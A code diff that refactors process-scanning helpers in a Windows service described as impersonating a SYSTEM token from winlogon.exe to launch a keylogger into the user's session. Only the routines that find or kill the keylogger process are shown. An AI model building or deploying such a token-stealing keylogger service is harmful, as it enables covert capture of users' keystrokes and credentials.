@@ -1,4 +1,4 @@
-﻿/* Tinky Winky - svc.exe
+/* Tinky Winky - svc.exe
  *
  * A service that impersonates a SYSTEM token taken from the interactive
  * session's winlogon.exe and launches the keylogger into that session's
@@ -425,74 +425,42 @@ static BOOL wait_state(SC_HANDLE service, DWORD wanted, DWORD timeout_ms) {
     }
 }
 
-/* Terminates winkey.exe processes whose image path matches the payload.
- * The job object covers the normal case; this sweeps stragglers from older runs.
- */
-static void kill_orphans(const wchar_t *payload) {
+/* Finds winkey.exe processes whose full image path equals `payload`. Returns
+ * the first PID, and terminates matches when `terminate` is set. */
+static DWORD scan_payload(const wchar_t *payload, BOOL terminate) {
     HANDLE          snapshot = CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0);
     PROCESSENTRY32W entry;
-    wchar_t         image[TINKY_PATH];
-
-    if (snapshot == INVALID_HANDLE_VALUE) {
-        return;
-    }
-    ZeroMemory(&entry, sizeof(entry));
-    entry.dwSize = sizeof(entry);
-    if (Process32FirstW(snapshot, &entry)) {
-        do {
-            HANDLE process;
-            DWORD  size = TINKY_PATH;
-
-            if (_wcsicmp(entry.szExeFile, TINKY_PAYLOAD) != 0) {
-                continue;
-            }
-            process = OpenProcess(PROCESS_QUERY_LIMITED_INFORMATION | PROCESS_TERMINATE, FALSE, entry.th32ProcessID);
-            if (process == NULL) {
-                continue;
-            }
-            if (QueryFullProcessImageNameW(process, 0, image, &size) && _wcsicmp(image, payload) == 0) {
-                (void)TerminateProcess(process, 0);
-            }
-            (void)CloseHandle(process);
-        } while (Process32NextW(snapshot, &entry));
-    }
-    (void)CloseHandle(snapshot);
-}
-
-/* PID of a winkey.exe whose image is our payload, 0 when none is running. */
-static DWORD payload_pid(void) {
-    HANDLE          snapshot = CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0);
-    PROCESSENTRY32W entry;
-    wchar_t         payload[TINKY_PATH];
     DWORD           found = 0;
 
     if (snapshot == INVALID_HANDLE_VALUE) {
         return 0;
     }
-    if (!module_dir(NULL, g_dir, TINKY_PATH) ||
-        !path_join(payload, TINKY_PATH, g_dir, TINKY_PAYLOAD)) {
-        (void)CloseHandle(snapshot);
-        return 0;
-    }
     ZeroMemory(&entry, sizeof(entry));
     entry.dwSize = sizeof(entry);
     if (Process32FirstW(snapshot, &entry)) {
         do {
-            HANDLE process;
-            DWORD  size = TINKY_PATH;
+            HANDLE  process;
+            DWORD   size = TINKY_PATH;
+            DWORD   access = PROCESS_QUERY_LIMITED_INFORMATION;
             wchar_t image[TINKY_PATH];
 
             if (_wcsicmp(entry.szExeFile, TINKY_PAYLOAD) != 0) {
                 continue;
             }
-            process = OpenProcess(PROCESS_QUERY_LIMITED_INFORMATION, FALSE,
-                                  entry.th32ProcessID);
+            if (terminate) {
+                access |= PROCESS_TERMINATE;
+            }
+            process = OpenProcess(access, FALSE, entry.th32ProcessID);
             if (process == NULL) {
                 continue;
             }
             if (QueryFullProcessImageNameW(process, 0, image, &size) &&
                 _wcsicmp(image, payload) == 0) {
-                found = entry.th32ProcessID;
+                if (terminate) {
+                    (void)TerminateProcess(process, 0);
+                } else {
+                    found = entry.th32ProcessID;
+                }
             }
             (void)CloseHandle(process);
             if (found != 0) {
@@ -502,6 +470,22 @@ static DWORD payload_pid(void) {
     }
     (void)CloseHandle(snapshot);
     return found;
+}
+
+/* The job object covers the normal case; this sweeps stragglers from old runs. */
+static void kill_orphans(const wchar_t *payload) {
+    (void)scan_payload(payload, TRUE);
+}
+
+/* PID of a winkey.exe whose image is our payload, 0 when none is running. */
+static DWORD payload_pid(void) {
+    wchar_t payload[TINKY_PATH];
+
+    if (!module_dir(NULL, g_dir, TINKY_PATH) ||
+        !path_join(payload, TINKY_PATH, g_dir, TINKY_PAYLOAD)) {
+        return 0;
+    }
+    return scan_payload(payload, FALSE);
 }
 
 static const wchar_t *state_name(DWORD state) {
